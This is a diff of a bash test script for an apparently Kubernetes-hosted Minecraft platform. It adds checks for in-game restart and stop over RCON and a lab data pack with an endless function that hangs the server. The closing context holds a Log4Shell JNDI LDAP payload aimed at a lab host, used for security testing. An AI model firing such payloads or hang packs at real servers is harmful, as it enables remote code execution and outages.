@@ -381,6 +381,70 @@ sees_lookup() {
   done
 }
 
+# ingame SERVER COMMAND runs a command past the platform, the way a plugin or a player with op does.
+ingame() {
+  root "$h" "
+    password=\$(k3s kubectl -n minecraft get secret $1-rcon -o jsonpath='{.data.password}' | base64 -d)
+    ip=\$(k3s kubectl -n minecraft get pod $1-0 -o jsonpath='{.status.podIP}')
+    timeout 40 python3 /root/rcon.py \$ip 25575 \"\$password\" 30 '$2'"
+  return 0
+}
+
+process_starts() { pod_field "$1" '.status.containerStatuses[?(@.name=="minecraft")].restartCount'; }
+now_is() { felis api main GET "/api/v1/servers/$1/status" | head -1 | tee /dev/stderr | jq -e "$2"; }
+
+# relaunched SERVER COUNT SECONDS waits until the process has started again COUNT times in the same pod and is ready.
+relaunched() {
+  local end=$((SECONDS + $3)) got=""
+  until [ "${got:-0}" -ge "$2" ]; do
+    ((SECONDS < end)) || { echo "started again ${got:-?} times"; now_is "$1" . ; return 1; }
+    sleep 3
+    got="$(process_starts "$1")"
+  done
+  client running "$1" 600
+}
+
+# hang_pack SERVER adds a data pack with a function that never ends.
+hang_pack() {
+  local path=world/datapacks part
+  for part in "" /hang /hang/data /hang/data/hang /hang/data/hang/function; do client folder "$1" "$path$part" || return; done
+  echo '{"pack":{"pack_format":61,"description":"lab"}}' > "$LAB/pack.mcmeta"
+  echo 'function hang:loop' > "$LAB/loop.mcfunction"
+  client upload "$1" "$path/hang/pack.mcmeta" "$LAB/pack.mcmeta" && client upload "$1" "$path/hang/data/hang/function/loop.mcfunction" "$LAB/loop.mcfunction"
+}
+
+group_restarts() {
+  local kind version name
+  root "$h" 'cat > /root/rcon.py' < "$HERE/rcon.py"
+  for kind in "paper 1.8.8" "paper 1.12.2" "paper 1.21.4" "paper $(client newest paper)" "purpur $(client newest purpur)"; do
+    version="${kind#* }" kind="${kind% *}"
+    name="$kind-${version//./-}"
+    say "$kind $version ends itself"
+    must "create $kind $version" client make "$name" "$kind" "$version" || continue
+    started "$name" "$kind $version" || continue
+    check "restart from inside the game" ingame "$name" restart
+    check "it is back by itself, in the same pod" relaunched "$name" 1 300
+    check "nothing was stopped and no crash is on record" now_is "$name" '.desiredState == "Running" and (.autoStop | not) and (.lastCrash | not)'
+    check "a second restart from inside the game" ingame "$name" restart
+    check "it is back again" relaunched "$name" 2 300
+    check "stop from inside the game" ingame "$name" stop
+    check "it stays stopped" client stays_stopped "$name"
+    check "the record says that the process ended normally" now_is "$name" '.desiredState == "Stopped" and .autoStop.reason == "Exited" and (.lastCrash | not)'
+    [ "$version" = 1.21.4 ] || continue
+
+    say "$kind $version hangs"
+    check "add the endless function" hang_pack "$name"
+    started "$name" "$kind $version with the endless function" || continue
+    check "allow endless functions" client run "$name" 'gamerule maxCommandChainLength 2147483647'
+    check "run it" ingame "$name" 'function hang:loop'
+    check "the server is back by itself" relaunched "$name" 1 420
+    check "the hang is on record as a crash" now_is "$name" '.desiredState == "Running" and .lastCrash.reason == "Unresponsive"'
+    console_of "$name"
+    root "$h" "k3s kubectl -n minecraft logs $name-0 -c minecraft --previous" > "$OUT/hang-$name.txt" 2>&1
+    check "it stops" client down "$name"
+  done
+}
+
 group_log4shell() {
   local evil="\${jndi:ldap://$NET.1:1389/x}" bare="$LAB/bare" url typing java
   summon="summon minecraft:villager 0 100 0 {CustomName:'{\"text\":\"$evil\"}',NoGravity:1b,Tags:[\"lab\"]}"
